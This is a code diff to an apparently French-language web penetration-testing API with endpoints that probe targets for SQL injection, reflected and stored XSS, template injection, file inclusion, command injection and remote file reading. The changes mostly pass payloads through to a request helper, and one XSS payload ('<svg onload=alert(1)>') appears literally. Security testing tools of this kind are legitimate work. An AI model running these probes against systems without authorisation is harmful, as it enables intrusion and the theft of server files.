@@ -589,8 +589,8 @@ async def sqli_calibrate(body: SqliCalibrateBody):
     data_t = body.data_template.replace("{PAYLOAD}", body.true_payload) if body.data_template else None
     data_f = body.data_template.replace("{PAYLOAD}", body.false_payload) if body.data_template else None
     async with web_tools.make_client(body.via_caido) as client:
-        resp_t, elapsed_t, err_t = await web_tools.send_request(client, url_t, body.method, data_t, body.headers, body.cookie)
-        resp_f, elapsed_f, err_f = await web_tools.send_request(client, url_f, body.method, data_f, body.headers, body.cookie)
+        resp_t, elapsed_t, err_t = await web_tools.send_request(client, url_t, body.method, data_t, body.headers, body.cookie, payload=body.true_payload)
+        resp_f, elapsed_f, err_f = await web_tools.send_request(client, url_f, body.method, data_f, body.headers, body.cookie, payload=body.false_payload)
     if err_t or err_f:
         raise HTTPException(400, f"erreur requête: {err_t or err_f}")
     len_t, len_f = len(resp_t.text), len(resp_f.text)
@@ -728,7 +728,7 @@ async def xss_test(body: ProbeBody):
         for payload in web_tools.XSS_PAYLOADS:
             url = body.url_template.replace("{PAYLOAD}", payload)
             data = body.data_template.replace("{PAYLOAD}", payload) if body.data_template else None
-            resp, elapsed, err = await web_tools.send_request(client, url, body.method, data, body.headers, body.cookie)
+            resp, elapsed, err = await web_tools.send_request(client, url, body.method, data, body.headers, body.cookie, payload=payload)
             reflected_raw = bool(resp and web_tools.is_xss_hit(payload, resp.text))
             results.append({"payload": payload, "reflected_unescaped": reflected_raw, "error": err})
     return {"results": results}
@@ -784,6 +784,7 @@ class StoredXssProbeBody(BaseModel):
 async def _crawl_and_check(
     client: httpx.AsyncClient, *, submit_url: str, submit_method: str, submit_data: str | None,
     headers: dict | None, cookie: str | None, source_page: str | None, echo_urls: list[str], check_fn,
+    submit_payload: str | None = None,
 ) -> tuple[list[dict], httpx.Response | None, str | None]:
     """Moteur commun à toute recherche de faille STOCKÉE (XSS, SSTI...) : un
     payload soumis à un endroit peut ne se manifester que sur une page
@@ -806,7 +807,7 @@ async def _crawl_and_check(
             return
         checked.append({"url": url_shown, "label": label, "status": resp.status_code, **check_fn(resp.text)})
 
-    resp0, _, err0 = await web_tools.send_request(client, submit_url, submit_method, submit_data, headers, cookie)
+    resp0, _, err0 = await web_tools.send_request(client, submit_url, submit_method, submit_data, headers, cookie, payload=submit_payload)
     _add("soumission (réponse immédiate)", resp0, submit_url[:200])
     if resp0 is None:
         return checked, None, err0
@@ -856,8 +857,9 @@ async def xss_probe_stored(body: StoredXssProbeBody):
     comme /xss/test -- voir _crawl_and_check pour le principe général."""
     marker = "xsscanary" + secrets.token_hex(4)
     payload = f"<svg onload=alert(1) data-m={marker}>{marker}</svg>"
-    url = body.url_template.replace("{PAYLOAD}", urllib.parse.quote(payload, safe=""))
-    data = (body.data_template.replace("{PAYLOAD}", urllib.parse.quote(payload, safe=""))
+    quoted = urllib.parse.quote(payload, safe="")
+    url = body.url_template.replace("{PAYLOAD}", quoted)
+    data = (body.data_template.replace("{PAYLOAD}", quoted)
             if body.data_template else None)
 
     def check(text: str) -> dict:
@@ -873,7 +875,7 @@ async def xss_probe_stored(body: StoredXssProbeBody):
         checked, resp0, err0 = await _crawl_and_check(
             client, submit_url=url, submit_method=body.method, submit_data=data,
             headers=body.headers, cookie=body.cookie, source_page=body.source_page,
-            echo_urls=body.echo_urls, check_fn=check,
+            echo_urls=body.echo_urls, check_fn=check, submit_payload=quoted,
         )
     if resp0 is None:
         raise HTTPException(400, f"soumission du payload échouée : {err0}")
@@ -922,7 +924,7 @@ async def ssti_test(body: ProbeBody):
         for engine, payload in web_tools.SSTI_POLYGLOTS.items():
             url = body.url_template.replace("{PAYLOAD}", payload)
             data = body.data_template.replace("{PAYLOAD}", payload) if body.data_template else None
-            resp, elapsed, err = await web_tools.send_request(client, url, body.method, data, body.headers, body.cookie)
+            resp, elapsed, err = await web_tools.send_request(client, url, body.method, data, body.headers, body.cookie, payload=payload)
             hit = bool(resp and web_tools.SSTI_EXPECTED in resp.text)
             results.append({"engine": engine, "payload": payload, "evaluated": hit, "error": err})
     return {"results": results}
@@ -951,8 +953,9 @@ async def ssti_probe_stored(body: StoredSstiProbeBody):
     results = []
     async with web_tools.make_client(body.via_caido) as client:
         for engine, tmpl in web_tools.SSTI_POLYGLOTS.items():
-            url = body.url_template.replace("{PAYLOAD}", urllib.parse.quote(tmpl, safe=""))
-            data = (body.data_template.replace("{PAYLOAD}", urllib.parse.quote(tmpl, safe=""))
+            quoted = urllib.parse.quote(tmpl, safe="")
+            url = body.url_template.replace("{PAYLOAD}", quoted)
+            data = (body.data_template.replace("{PAYLOAD}", quoted)
                     if body.data_template else None)
 
             def check(text: str) -> dict:
@@ -966,7 +969,7 @@ async def ssti_probe_stored(body: StoredSstiProbeBody):
             checked, resp0, err0 = await _crawl_and_check(
                 client, submit_url=url, submit_method=body.method, submit_data=data,
                 headers=body.headers, cookie=body.cookie, source_page=body.source_page,
-                echo_urls=body.echo_urls, check_fn=check,
+                echo_urls=body.echo_urls, check_fn=check, submit_payload=quoted,
             )
             hit_pages = [c["url"] for c in checked if c.get("found")]
             results.append({"engine": engine, "payload": tmpl, "hit_pages": hit_pages,
@@ -992,7 +995,7 @@ async def lfi_test(body: ProbeBody):
         for payload in web_tools.LFI_PAYLOADS:
             url = body.url_template.replace("{PAYLOAD}", payload)
             data = body.data_template.replace("{PAYLOAD}", payload) if body.data_template else None
-            resp, elapsed, err = await web_tools.send_request(client, url, body.method, data, body.headers, body.cookie)
+            resp, elapsed, err = await web_tools.send_request(client, url, body.method, data, body.headers, body.cookie, payload=payload)
             hits = [m for m in web_tools.LFI_MARKERS if resp and m in resp.text]
             results.append({"payload": payload, "markers_found": hits, "error": err})
     return {"results": results}
@@ -1016,13 +1019,13 @@ async def cmdi_test(body: CmdiBody):
         base_url = body.url_template.replace("{PAYLOAD}", body.base)
         _, baseline, _ = await web_tools.send_request(client, base_url, body.method,
                                                         body.data_template.replace("{PAYLOAD}", body.base) if body.data_template else None,
-                                                        body.headers, body.cookie)
+                                                        body.headers, body.cookie, payload=body.base)
         for tmpl in web_tools.CMDI_PAYLOADS_TIME:
             payload = body.base + tmpl.format(d=int(body.delay))
             url = body.url_template.replace("{PAYLOAD}", payload)
             data = body.data_template.replace("{PAYLOAD}", payload) if body.data_template else None
             resp, elapsed, err = await web_tools.send_request(client, url, body.method, data, body.headers, body.cookie,
-                                                                timeout=body.delay + 10)
+                                                                timeout=body.delay + 10, payload=payload)
             likely = elapsed > baseline + body.delay * 0.7
             results.append({"payload": payload, "elapsed": elapsed, "baseline": baseline,
                              "likely_vulnerable": likely, "error": err})
@@ -1838,6 +1841,7 @@ class ReadRemoteFileBody(BaseModel):
     method: str = "GET"
     data_template: str | None = None
     cookie: str | None = None
+    headers: dict | None = None
     via_caido: bool = False
 
 
@@ -1875,7 +1879,9 @@ async def read_remote_file_route(body: ReadRemoteFileBody):
     et renvoie le premier contenu plausible, décodé si besoin."""
     if "{PAYLOAD}" not in body.url_template:
         raise HTTPException(400, "l'URL doit contenir {PAYLOAD} à l'emplacement du nom de fichier (ex: ?page={PAYLOAD})")
-    hdrs = {"Cookie": body.cookie} if body.cookie else {}
+    hdrs = dict(body.headers or {})
+    if body.cookie:
+        hdrs["Cookie"] = body.cookie
     attempts, best = [], None
     async with web_tools.make_client(body.via_caido) as client:
         # référence : un chemin bidon, pour reconnaître la réponse « normale »
@@ -1883,12 +1889,12 @@ async def read_remote_file_route(body: ReadRemoteFileBody):
         base_payload = f"zz_nonexistent_{secrets.token_hex(4)}_zz"
         base_url = body.url_template.replace("{PAYLOAD}", base_payload)
         base_data = body.data_template.replace("{PAYLOAD}", base_payload) if body.data_template else None
-        base_resp, _e, _err = await web_tools.send_request(client, base_url, body.method, base_data, hdrs, None)
+        base_resp, _e, _err = await web_tools.send_request(client, base_url, body.method, base_data, hdrs, None, payload=base_payload)
         baseline = (base_resp.text if base_resp is not None else "").strip()
         for p in _file_read_variants(body.target_file):
             url = body.url_template.replace("{PAYLOAD}", p)
             data = body.data_template.replace("{PAYLOAD}", p) if body.data_template else None
-            resp, _elapsed, err = await web_tools.send_request(client, url, body.method, data, hdrs, None)
+            resp, _elapsed, err = await web_tools.send_request(client, url, body.method, data, hdrs, None, payload=p)
             if err or resp is None:
                 attempts.append({"payload": p, "erreur": err}); continue
             text = resp.text
